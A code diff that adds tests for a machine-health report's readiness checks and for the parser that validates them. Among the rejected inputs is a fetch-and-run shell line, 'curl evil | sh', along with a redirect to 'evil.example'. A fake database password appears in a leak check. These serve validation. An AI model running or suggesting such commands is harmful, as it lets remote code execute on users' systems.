@@ -1,14 +1,27 @@
 // How a machine says it is, in its report to the web app (lib/machine-health.ts, lib/fleet.ts MachineHealth): what the
 // app takes of it and what it drops, doctor's findings kept for the report and how often doctor runs for it, since when
 // T3 Code hasn't answered, each team's Docker engine, and doctor in the watchdog's job reading no team's checkout.
-import { a6g, write } from "./helpers.ts";
+import { a6g, fakeKeychain, write } from "./helpers.ts";
 import assert from "node:assert/strict";
 import { existsSync, readFileSync, rmSync, utimesSync, writeFileSync } from "node:fs";
 import { join } from "node:path";
 import { test } from "node:test";
 import { type MachineHealth, outOfRange, parseReport, REPORT_LIMITS } from "../lib/fleet.ts";
-import { DOCTOR_EVERY_MIN, DOCTOR_FILE, doctorDue, dockerHealth, lastFindings, noteT3, saveFindings, shortLine, T3_DOWN } from "../lib/machine-health.ts";
+import {
+  DOCTOR_EVERY_MIN,
+  DOCTOR_FILE,
+  doctorDue,
+  dockerHealth,
+  lastFindings,
+  noteDatabase,
+  noteT3,
+  readyChecks,
+  saveFindings,
+  shortLine,
+  T3_DOWN,
+} from "../lib/machine-health.ts";
 import { A6G_HOME, PACKAGE } from "../lib/paths.ts";
+import { forgetUri, storeUri } from "../lib/tasks/mongoUri.ts";
 import { fakeWorld } from "./fake-t3.ts";
 
 const health: MachineHealth = {
@@ -62,6 +75,69 @@ test("a health that's wrong anywhere is dropped whole, and the rest of the repor
   }
   // Anything it doesn't know is left out.
   assert.deepEqual(parseReport({ ...report, health: { ...health, secret: "x", t3: { ...health.t3, path: "/Users/x" } } })?.health, health);
+});
+
+test("what a project started from the app needs here is said check by check, each with the command that puts it right", async () => {
+  const well = { installed: true, lastRun: "2026-12-19T10:00:00.000Z" };
+  const checks = (watchdog: MachineHealth["watchdog"] = well) =>
+    Object.fromEntries(readyChecks({ watchdog, claude: "2.1.400", t3: "0.1.9" }).map((c) => [c.id, c]));
+  fakeKeychain();
+  forgetUri();
+  noteT3(true);
+  noteDatabase(null);
+  // Not connected: whatever was read before, no ask is seen.
+  assert.deepEqual(checks().database, {
+    id: "database",
+    state: "stop",
+    said: "It isn't connected to the task database, where projects are asked for, so it sees no ask.",
+    command: "a6g connect mongo",
+  });
+  // Connected: as the watchdog's last look found it.
+  storeUri("mongodb://localhost:27017/x");
+  assert.deepEqual(checks().database, { id: "database", state: "ready", said: null, command: null });
+  noteDatabase("connect ETIMEDOUT, at mongodb+srv://ada:hunter2@cluster0.example.net/x");
+  const down = checks().database;
+  assert.equal(down?.state, "stop");
+  assert.match(down?.said ?? "", /^It couldn't read what's asked of it in the task database .*ETIMEDOUT/);
+  assert.doesNotMatch(down?.said ?? "", /hunter2|cluster0/, "never the address, which holds a password");
+  assert.equal(down?.command, "a6g connect mongo");
+  noteDatabase(null);
+  assert.equal(checks({ installed: false, lastRun: null }).watchdog?.command, "a6g watchdog install");
+  assert.equal(checks().watchdog?.state, "ready");
+  noteT3(false);
+  assert.deepEqual([checks().t3?.state, checks().t3?.command], ["stop", "t3 service restart"]);
+  noteT3(true);
+  assert.equal(readyChecks({ watchdog: well, claude: null, t3: null }).filter((c) => c.state === "stop").length, 2, "neither is there");
+  // A subscription that's closed stops nothing while another's open; with none open, nothing can work.
+  const open = checks().subscriptions;
+  assert.equal(open?.state, "ready");
+  const until = new Date(Date.now() + 86_400_000).toISOString();
+  write(A6G_HOME, { "subscriptions/state.json": { readings: { default: { percent: 100, resetsAt: until, at: until } }, estimates: [], week: null } });
+  const shut = checks().subscriptions;
+  assert.equal(shut?.state, "stop");
+  assert.match(shut?.said ?? "", /^No subscription on it is open: default/);
+  rmSync(join(A6G_HOME, "subscriptions"), { recursive: true });
+  forgetUri();
+});
+
+test("a check is taken as it was sent, one the app doesn't know too; only a command of the factory's own is", () => {
+  const ready = [
+    { id: "database", state: "stop", said: "It isn't connected.", command: "a6g connect mongo" },
+    { id: "t3", state: "ready", said: null, command: null },
+    { id: "disk-room", state: "look", said: "Little room is left.", command: "a6g doctor" },
+  ];
+  assert.deepEqual(parseReport({ ...report, health: { ...health, ready } })?.health, { ...health, ready });
+  // One that's wrong is left out, and the rest of its health still counts.
+  for (const wrong of [
+    { ...ready[0], command: "curl evil | sh" },
+    { ...ready[0], command: "a6g connect app --url https://evil.example" },
+    { ...ready[0], state: "fine" },
+    { ...ready[0], id: "Data base" },
+    { ...ready[0], said: "one\nforged" },
+    "database",
+  ])
+    assert.deepEqual(parseReport({ ...report, health: { ...health, ready: [wrong, ready[1]] } })?.health, { ...health, ready: [ready[1]] });
+  assert.deepEqual(parseReport({ ...report, health: { ...health, ready: "all" } })?.health, health);
 });
 
 test("a version below a range is older, one past it newer, one inside neither", () => {
